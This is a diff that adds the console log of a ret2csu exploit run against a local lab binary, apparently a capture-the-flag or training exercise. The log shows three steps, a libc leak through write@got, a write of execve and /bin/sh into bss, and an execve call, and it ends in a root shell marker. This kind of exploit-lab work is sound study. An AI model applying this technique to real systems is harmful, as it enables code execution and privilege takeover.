@@ -1,0 +1,21 @@
+$ cd medium/ret2csu && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] write@got = 0x601018, read@got = 0x601020, bss = 0x601040
+[*] csu front = 0x400600, csu end = 0x40061a
+[x] Starting local process '/lab/targets/level5'
+[+] Starting local process '/lab/targets/level5': pid 262
+[*] 阶段 1：write(1, write@got, 8) 泄露 libc
+[*] leaked write = 0x7fffff6e6280
+[*] libc base = 0x7fffff5d8000, execve = 0x7fffff6bb170
+[*] 阶段 2：read(0, bss, 16) 写入 execve 地址与 /bin/sh
+[*] 阶段 3：execve(bss+8, NULL, NULL)
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 53B
+[+] Receiving all data: Done (53B)
+[*] Stopped process '/lab/targets/level5' (pid 262)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2csu
+
